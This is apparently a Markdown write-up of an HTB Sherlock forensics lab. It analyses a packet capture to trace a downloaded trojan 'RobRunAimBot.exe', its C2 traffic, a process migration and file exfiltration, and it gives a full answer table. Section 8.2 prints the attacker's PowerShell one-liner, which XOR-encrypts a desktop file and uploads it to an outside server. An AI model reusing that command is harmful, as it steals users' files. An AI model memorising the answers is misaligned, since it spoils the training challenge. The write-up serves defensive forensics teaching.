@@ -1,0 +1,680 @@
+# HTB Sherlock: CincoDeTiburon — Detailed Write-up
+
+> **Difficulty:** Very Easy  
+> **Category:** Digital Forensics / Network Forensics  
+> **Capture:** `CincoDeTiburon.pcapng`  
+> **Tools:** Wireshark, TShark, `strings`, Python 3  
+> **All timestamps in this write-up are UTC.**
+
+## 1. Scenario
+
+A mother is concerned about her son Blue's computer activity. She installed Wireshark and captured traffic while he was using the machine.
+
+The objective is to analyse the PCAPNG file, identify a downloaded malicious executable, trace its command-and-control traffic, identify the process execution and migration evidence, and recover an exfiltrated document.
+
+The capture is a **PCAPNG** file. Besides ordinary network packets, this particular capture contains process metadata in custom PCAPNG blocks. That metadata is important for answering the PID, parent PID, process start time, and process-migration questions.
+
+## 2. Answer Summary
+
+| Task | Question | Answer |
+|---:|---|---|
+| 1 | Site the victim downloaded the malicious file from | `www.w3ch43t3rz.com` |
+| 2 | Malicious filename | `RobRunAimBot.exe` |
+| 3 | IP the malicious file connected to | `10.0.0.6` |
+| 4 | PID of the malicious process | `11164` |
+| 5 | Process start time (UTC) | `2026-12-07 02:02:40` |
+| 6 | Parent process and PPID | `firefox.exe:8368` |
+| 7 | Migrated-to process and PID | `explorer.exe:4680` |
+| 8 | Exfiltration IP and port | `209.94.62.96:4321` |
+| 9 | Full path of the exfiltrated file | `C:\Users\Blue\Desktop\SECRET.txt` |
+| 10 | Encryption key | `H3sN0tC0mingH0m3` |
+| 11 | Secret in the exfiltrated document | `MomStillThinksImGood123` |
+
+---
+
+## 3. Initial PCAP Triage
+
+Start by extracting the archive and opening the capture in Wireshark.
+
+```bash
+unzip CincoDeTiburon.zip
+wireshark CincoDeTiburon.pcapng
+```
+
+If the archive asks for a password, use the password supplied with the Sherlock download.
+
+Before focusing on individual packets, inspect the capture at a high level:
+
+- **Statistics → Capture File Properties** — capture format, interfaces, and capture information.
+- **Statistics → Protocol Hierarchy** — identify the main protocols.
+- **Statistics → Endpoints** — identify active hosts.
+- **Statistics → Conversations → TCP** — identify long-lived or high-volume TCP conversations.
+
+The victim workstation is `10.0.0.34`. One of the notable remote addresses is `209.94.62.96`; the malware also communicates with an internal address, `10.0.0.6`.
+
+Useful starting display filters:
+
+```wireshark
+ip.addr == 10.0.0.34
+ip.addr == 209.94.62.96
+ip.addr == 10.0.0.6
+
+tcp
+http
+dns
+```
+
+## 4. Find the Malicious Download
+
+### 4.1 Search for the unusual HTTP port
+
+The victim downloads the executable over HTTP on TCP port `1234`, which is not a standard HTTP port.
+
+Start with:
+
+```wireshark
+tcp.port == 1234
+```
+
+To see only traffic going to the server:
+
+```wireshark
+ip.dst == 209.94.62.96 && tcp.dstport == 1234
+```
+
+To see traffic in either direction between the two endpoints:
+
+```wireshark
+ip.addr == 209.94.62.96 && tcp.port == 1234
+```
+
+Because the service uses a non-standard port, Wireshark may not automatically dissect it as HTTP.
+
+Use **Analyze → Decode As…**, choose TCP port `1234`, and decode it as HTTP.
+
+With TShark:
+
+```bash
+tshark -r CincoDeTiburon.pcapng -d tcp.port==1234,http \
+  -Y 'http.request' \
+  -T fields \
+  -e frame.time_utc -e ip.src -e tcp.srcport \
+  -e ip.dst -e tcp.dstport -e http.host \
+  -e http.request.method -e http.request.uri
+```
+
+### 4.2 Identify the website and filename
+
+The HTTP request contains:
+
+```http
+GET /download/RobRunAimBot.exe HTTP/1.1
+Host: www.w3ch43t3rz.com:1234
+```
+
+The HTTP response also confirms the filename in its `Content-Disposition` header:
+
+```http
+Content-Disposition: attachment; filename=RobRunAimBot.exe
+```
+
+Therefore:
+
+- **Task 1:** `www.w3ch43t3rz.com`
+- **Task 2:** `RobRunAimBot.exe`
+
+You can independently locate the request with these filters after decoding port 1234 as HTTP:
+
+```wireshark
+http.request.method == "GET"
+http.host contains "w3ch43t3rz"
+http.request.uri contains "RobRunAimBot.exe"
+http.host contains "www.w3ch43t3rz.com"
+http.response.code == 200
+```
+
+The broad TCP-only alternatives, which work even before HTTP decoding, are:
+
+```wireshark
+tcp.port == 1234
+ip.addr == 209.94.62.96 && tcp.port == 1234
+ip.src == 10.0.0.34 && tcp.dstport == 1234
+ip.dst == 10.0.0.34 && tcp.srcport == 1234
+```
+
+### 4.3 Recover or inspect the downloaded executable
+
+In Wireshark, use **File → Export Objects → HTTP** and look for `RobRunAimBot.exe`.
+
+You can also right-click a packet in the download conversation and choose **Follow → TCP Stream**.
+
+The downloaded response is a Windows PE executable. Its HTTP response reports a content length of 7,680 bytes.
+
+## 5. Identify the Malware's Connection
+
+The executable contains the address `10.0.0.6`, and the capture shows a TCP conversation between the victim (`10.0.0.34`) and that address on port `9876`.
+
+Use:
+
+```wireshark
+ip.addr == 10.0.0.6
+```
+
+Narrow it to the C2 conversation:
+
+```wireshark
+tcp.port == 9876
+ip.addr == 10.0.0.6 && tcp.port == 9876
+ip.src == 10.0.0.34 && ip.dst == 10.0.0.6 && tcp.dstport == 9876
+ip.src == 10.0.0.6 && ip.dst == 10.0.0.34 && tcp.srcport == 9876
+```
+
+The traffic uses TLS, so the application data is encrypted in the packet capture. The destination can still be identified from the IP and TCP headers.
+
+The connection is to `10.0.0.6:9876`.
+
+**Task 3 answer:** `10.0.0.6`
+
+In Wireshark, right-click a packet in this conversation and select **Follow → TCP Stream** to inspect the complete conversation and its timing.
+
+The stream numbers vary between capture versions, so identify the stream from the endpoint/port filter rather than assuming a fixed `tcp.stream` value.
+
+## 6. Process Investigation: PID, Start Time, Parent Process
+
+### 6.1 Why ordinary packet filters are not enough
+
+This PCAPNG contains process information in custom blocks with block type `0x00000BAD`.
+
+These are not normal Ethernet/IP/TCP packets, so normal display filters such as `ip.addr` or `tcp.port` will not expose their process fields.
+
+A quick first pass is to search the printable strings in the capture:
+
+```bash
+strings -a CincoDeTiburon.pcapng | grep -i -E \
+  'RobRunAimBot|firefox.exe|explorer.exe|powershell.exe|SECRET.txt|H3sN0tC0mingH0m3'
+```
+
+This reveals the executable name, its path, the parent executable name, the later `explorer.exe` process, and the PowerShell command line.
+
+To extract the numeric process fields and timestamp accurately, parse the custom blocks.
+
+### 6.2 Parse the process metadata blocks with Python
+
+Save the following as `parse_process_blocks.py`:
+
+```python
+#!/usr/bin/env python3
+"""Extract process records from this Sherlock's custom PCAPNG blocks."""
+
+from __future__ import annotations
+
+import datetime as dt
+import struct
+import sys
+from pathlib import Path
+
+
+def decode_text(value: bytes) -> str:
+    return value.rstrip(b"\x00").decode("utf-8", errors="replace").replace("\x00", " ")
+
+
+def parse_capture(path: Path) -> None:
+    data = path.read_bytes()
+    offset = 0
+
+    while offset + 12 <= len(data):
+        block_type, block_length = struct.unpack_from("<II", data, offset)
+
+        if block_length < 12 or offset + block_length > len(data):
+            raise ValueError(f"Invalid PCAPNG block at offset {offset}")
+
+        # 0xBAD is the custom process-metadata block used in this capture.
+        if block_type == 0x00000BAD:
+            record = data[offset + 8 : offset + block_length - 4]
+            if len(record) >= 16:
+                pid = struct.unpack_from("<I", record, 12)[0]
+                fields: dict[int, bytes] = {}
+                pos = 16
+
+                while pos + 4 <= len(record):
+                    field_id, field_length = struct.unpack_from("<HH", record, pos)
+                    pos += 4
+                    value = record[pos : pos + field_length]
+                    fields[field_id] = value
+                    pos += (field_length + 3) & ~3  # 32-bit alignment
+                    if field_id == 0:
+                        break
+
+                name = decode_text(fields.get(2, b""))
+                image = decode_text(fields.get(3, b""))
+                command = decode_text(fields.get(4, b""))
+                ppid_data = fields.get(5, b"")
+                ppid = struct.unpack("<I", ppid_data)[0] if len(ppid_data) == 4 else None
+                user = decode_text(fields.get(7, b""))
+
+                timestamp = ""
+                timestamp_data = fields.get(9, b"")
+                if len(timestamp_data) == 8:
+                    # This capture stores Unix time in nanoseconds in field 9.
+                    timestamp_ns = struct.unpack("<Q", timestamp_data)[0]
+                    timestamp = dt.datetime.fromtimestamp(
+                        timestamp_ns / 1_000_000_000, tz=dt.timezone.utc
+                    ).isoformat(timespec="milliseconds")
+
+                print(f"PID:       {pid}")
+                print(f"Name:      {name}")
+                print(f"Image:     {image}")
+                print(f"PPID:      {ppid}")
+                print(f"User:      {user}")
+                print(f"Start UTC: {timestamp}")
+                if command:
+                    print(f"Command:   {command}")
+                print("-" * 72)
+
+        offset += block_length
+
+
+if __name__ == "__main__":
+    if len(sys.argv) != 2:
+        raise SystemExit(f"Usage: {sys.argv[0]} CincoDeTiburon.pcapng")
+    parse_capture(Path(sys.argv[1]))
+```
+
+Run it:
+
+```bash
+python3 parse_process_blocks.py CincoDeTiburon.pcapng
+```
+
+The process record for `RobRunAimBot.exe` contains:
+
+- Process name: `RobRunAimBot.exe`
+- PID: `11164`
+- Image path: `C:\Users\Blue\Downloads\RobRunAimBot.exe`
+- Parent PID (PPID): `8368`
+- User: `DESKTOP-795CAQN\Blue`
+- Start timestamp: `2026-12-07T02:02:40.739Z`
+
+A separate process record identifies PID `8368` as `firefox.exe`, so the parent process and PPID are `firefox.exe:8368`.
+
+**Task 4 answer:** `11164`
+
+**Task 5 answer:** `2026-12-07 02:02:40`
+
+**Task 6 answer:** `firefox.exe:8368`
+
+> The source timestamp contains sub-second precision (`.739Z`). The Sherlock answer format asks for whole seconds, so submit `2026-12-07 02:02:40`.
+
+## 7. Identify the Migrated-To Process
+
+The process metadata also contains an `explorer.exe` record:
+
+- Process name: `explorer.exe`
+- PID: `4680`
+- Image path: `C:\Windows\explorer.exe`
+
+This is the process the attacker migrated into.
+
+The later C2 activity continues after the original malware process starts, and the process metadata identifies the target process as `explorer.exe` with PID `4680`.
+
+**Task 7 answer:** `explorer.exe:4680`
+
+To inspect the C2 traffic around the migration, return to:
+
+```wireshark
+ip.addr == 10.0.0.6 && tcp.port == 9876
+```
+
+Use **Statistics → Conversations → TCP** to compare the separate connections to port `9876`, and use **Follow TCP Stream** on each relevant conversation.
+
+## 8. Find the Exfiltration
+
+### 8.1 Locate the outbound POST
+
+The process metadata includes a PowerShell command line that reads `SECRET.txt`, XORs its bytes with a repeating key, and uploads the result to:
+
+```text
+http://209.94.62.96:4321/stash
+```
+
+Search for the destination and port:
+
+```wireshark
+ip.addr == 209.94.62.96 && tcp.port == 4321
+ip.dst == 209.94.62.96 && tcp.dstport == 4321
+ip.src == 10.0.0.34 && ip.dst == 209.94.62.96 && tcp.dstport == 4321
+```
+
+The request is an HTTP `POST` to `/stash`.
+
+Since port `4321` is also non-standard for HTTP, decode it as HTTP using **Analyze → Decode As…** or TShark:
+
+```bash
+tshark -r CincoDeTiburon.pcapng -d tcp.port==4321,http \
+  -Y 'ip.addr == 209.94.62.96 && tcp.port == 4321'
+```
+
+Useful HTTP filters after decoding:
+
+```wireshark
+http.request.method == "POST"
+http.request.uri == "/stash"
+http.host contains "209.94.62.96"
+http.request.method == "POST" && http.request.uri == "/stash"
+```
+
+The captured request is:
+
+```http
+POST /stash HTTP/1.1
+Host: 209.94.62.96:4321
+Content-Length: 851
+Expect: 100-continue
+Connection: Keep-Alive
+```
+
+The upload body is 851 bytes of XOR-encrypted data. The server responds with HTTP 200 and `ok`.
+
+**Task 8 answer:** `209.94.62.96:4321`
+
+### 8.2 Extract the exfiltrated file path and encryption key
+
+The PowerShell process command line in the process metadata contains the complete operation:
+
+```powershell
+$k=[Text.Encoding]::ASCII.GetBytes('H3sN0tC0mingH0m3');
+$d=[IO.File]::ReadAllBytes('C:\Users\Blue\Desktop\SECRET.txt');
+for($i=0;$i -lt $d.Length;$i++){
+    $d[$i]=$d[$i] -bxor $k[$i % $k.Length]
+};
+(New-Object Net.WebClient).UploadData('http://209.94.62.96:4321/stash','POST',$d)
+```
+
+This provides three critical values:
+
+- Source file: `C:\Users\Blue\Desktop\SECRET.txt`
+- XOR key: `H3sN0tC0mingH0m3`
+- Destination: `209.94.62.96:4321`
+
+**Task 9 answer:** `C:\Users\Blue\Desktop\SECRET.txt`
+
+**Task 10 answer:** `H3sN0tC0mingH0m3`
+
+## 9. Decrypt the Exfiltrated Document
+
+The PowerShell script uses a repeating-key XOR operation.
+
+Each byte is XORed against the corresponding key byte, wrapping to the beginning of the key when it reaches the end.
+
+First, extract the **HTTP POST body only** from the TCP stream.
+
+In Wireshark, use **File → Export Objects → HTTP** if the POST body is offered there.
+
+Alternatively, follow the TCP stream and save the raw data, then isolate the 851-byte body from the HTTP headers.
+
+Save the body as `upload.bin`.
+
+Use this Python script to decrypt it:
+
+```python
+from pathlib import Path
+
+key = b"H3sN0tC0mingH0m3"
+encrypted = Path("upload.bin").read_bytes()
+
+plaintext = bytes(
+    byte ^ key[index % len(key)]
+    for index, byte in enumerate(encrypted)
+)
+
+Path("decrypted_SECRET.txt").write_bytes(plaintext)
+print(plaintext.decode("utf-8", errors="replace"))
+```
+
+The decrypted document is a personal journal. It says the installer password is:
+
+```text
+MomStillThinksImGood123
+```
+
+**Task 11 answer:** `MomStillThinksImGood123`
+
+---
+
+## 10. Wireshark Display Filter Cheat Sheet — Search Combinations
+
+The following filters cover the useful combinations for this investigation.
+
+In Wireshark:
+
+- `ip.addr` and `tcp.port` match either direction.
+- `ip.src` and `ip.dst` are directional.
+- `tcp.srcport` and `tcp.dstport` are directional.
+- `&&` means AND.
+- `||` means OR.
+- `!` means NOT.
+- Parentheses group expressions.
+
+### 10.1 General host and protocol filters
+
+```wireshark
+ip.addr == 10.0.0.34
+ip.src == 10.0.0.34
+ip.dst == 10.0.0.34
+
+ip.addr == 209.94.62.96
+ip.src == 209.94.62.96
+ip.dst == 209.94.62.96
+
+ip.addr == 10.0.0.6
+ip.src == 10.0.0.6
+ip.dst == 10.0.0.6
+
+tcp
+udp
+dns
+http
+tls
+```
+
+### 10.2 Download server — `209.94.62.96:1234`
+
+```wireshark
+tcp.port == 1234
+tcp.srcport == 1234
+tcp.dstport == 1234
+
+ip.addr == 209.94.62.96 && tcp.port == 1234
+
+ip.src == 10.0.0.34 && tcp.dstport == 1234
+
+ip.dst == 209.94.62.96 && tcp.dstport == 1234
+
+ip.src == 209.94.62.96 && tcp.srcport == 1234
+
+ip.addr == 10.0.0.34 && ip.addr == 209.94.62.96 && tcp.port == 1234
+```
+
+### 10.3 Download request and filename
+
+Decode TCP port `1234` as HTTP first.
+
+```wireshark
+http.request
+
+http.request.method == "GET"
+
+http.host contains "w3ch43t3rz"
+
+http.host contains "www.w3ch43t3rz.com"
+
+http.request.uri contains "RobRunAimBot.exe"
+
+http.request.method == "GET" && http.request.uri contains "RobRunAimBot.exe"
+
+http.response.code == 200
+```
+
+### 10.4 C2 server — `10.0.0.6:9876`
+
+```wireshark
+tcp.port == 9876
+tcp.srcport == 9876
+tcp.dstport == 9876
+
+ip.addr == 10.0.0.6
+
+ip.addr == 10.0.0.6 && tcp.port == 9876
+
+ip.src == 10.0.0.34 && ip.dst == 10.0.0.6 && tcp.dstport == 9876
+
+ip.src == 10.0.0.6 && ip.dst == 10.0.0.34 && tcp.srcport == 9876
+
+ip.addr == 10.0.0.34 && ip.addr == 10.0.0.6 && tcp.port == 9876
+```
+
+### 10.5 Exfiltration server — `209.94.62.96:4321`
+
+```wireshark
+tcp.port == 4321
+tcp.srcport == 4321
+tcp.dstport == 4321
+
+ip.addr == 209.94.62.96 && tcp.port == 4321
+
+ip.dst == 209.94.62.96 && tcp.dstport == 4321
+
+ip.src == 10.0.0.34 && ip.dst == 209.94.62.96 && tcp.dstport == 4321
+
+ip.src == 209.94.62.96 && ip.dst == 10.0.0.34 && tcp.srcport == 4321
+
+ip.addr == 10.0.0.34 && ip.addr == 209.94.62.96 && tcp.port == 4321
+```
+
+After decoding port `4321` as HTTP:
+
+```wireshark
+http.request.method == "POST"
+
+http.request.uri == "/stash"
+
+http.request.method == "POST" && http.request.uri == "/stash"
+
+http.host contains "209.94.62.96"
+```
+
+### 10.6 Combine multiple indicators
+
+Use `&&` for AND, `||` for OR, `!` for NOT, and parentheses to group expressions.
+
+```wireshark
+(ip.addr == 10.0.0.6 || ip.addr == 209.94.62.96) && tcp
+
+(tcp.port == 1234 || tcp.port == 4321) && ip.addr == 209.94.62.96
+
+(ip.addr == 10.0.0.34 && tcp) && !(tcp.port == 80 || tcp.port == 443)
+```
+
+The second example is a general filter combination; for this capture, use the more specific port/IP filters above to avoid filtering out the download or exfiltration traffic unintentionally.
+
+### 10.7 Find and inspect TCP streams
+
+```wireshark
+tcp.stream eq 0
+```
+
+Replace `0` with the stream number shown in the packet details.
+
+Stream IDs are assigned by Wireshark and can vary, so first filter by the IP addresses and ports, then inspect the `tcp.stream` value.
+
+---
+
+## 11. TShark Command Reference
+
+These commands are useful when you prefer the terminal or want to document your investigation steps.
+
+### Capture information
+
+```bash
+capinfos CincoDeTiburon.pcapng
+```
+
+### IP endpoints
+
+```bash
+tshark -r CincoDeTiburon.pcapng -q -z endpoints,ip
+```
+
+### TCP conversations
+
+```bash
+tshark -r CincoDeTiburon.pcapng -q -z conv,tcp
+```
+
+### Show all packets involving the victim
+
+```bash
+tshark -r CincoDeTiburon.pcapng -Y 'ip.addr == 10.0.0.34'
+```
+
+### Show the download request
+
+Decode the non-standard HTTP port:
+
+```bash
+tshark -r CincoDeTiburon.pcapng -d tcp.port==1234,http \
+  -Y 'http.request.uri contains "RobRunAimBot.exe"'
+```
+
+### Show C2 traffic
+
+```bash
+tshark -r CincoDeTiburon.pcapng \
+  -Y 'ip.addr == 10.0.0.6 && tcp.port == 9876'
+```
+
+### Show exfiltration traffic
+
+Decode TCP port 4321 as HTTP:
+
+```bash
+tshark -r CincoDeTiburon.pcapng -d tcp.port==4321,http \
+  -Y 'ip.addr == 209.94.62.96 && tcp.port == 4321'
+```
+
+---
+
+## 12. Investigation Timeline
+
+| Time (UTC) | Event |
+|---|---|
+| `02:02:29` | HTTP response serves `RobRunAimBot.exe` from `www.w3ch43t3rz.com:1234`. |
+| `02:02:40.739` | Process metadata records the start of `RobRunAimBot.exe` (PID `11164`). |
+| `02:02:52` | C2 conversation to `10.0.0.6:9876` is observed. |
+| `02:06:19` | A later C2 TCP conversation begins. |
+| `02:07:02.395` | Process metadata records the PowerShell process that stages the file for exfiltration. |
+| `02:07:16` | The encrypted document is sent in an HTTP POST to `209.94.62.96:4321/stash`; the server replies successfully. |
+
+---
+
+## 13. Key Findings
+
+1. Blue downloaded `RobRunAimBot.exe` from `www.w3ch43t3rz.com` over HTTP on TCP port `1234`.
+2. The malicious process was PID `11164`, launched by `firefox.exe` (PPID `8368`).
+3. The malware communicated with `10.0.0.6` on TCP port `9876`.
+4. The attacker migrated to `explorer.exe` (PID `4680`).
+5. PowerShell read `C:\Users\Blue\Desktop\SECRET.txt`, encrypted it with repeating-key XOR, and uploaded it to `209.94.62.96:4321`.
+6. Decrypting the 851-byte HTTP body reveals the journal secret `MomStillThinksImGood123`.
+
+---
+
+## 14. Notes for Publishing
+
+- Do not commit the original PCAPNG or ZIP unless you have permission to redistribute the Sherlock artifact.
+- Publish the analysis and your own helper script instead.
+- Keep the task answers in a spoiler section if your repository is intended as a learning resource.
+- This write-up is for an authorised HTB training lab and defensive digital-forensics practice.
+
+---
+
+**End of write-up.**
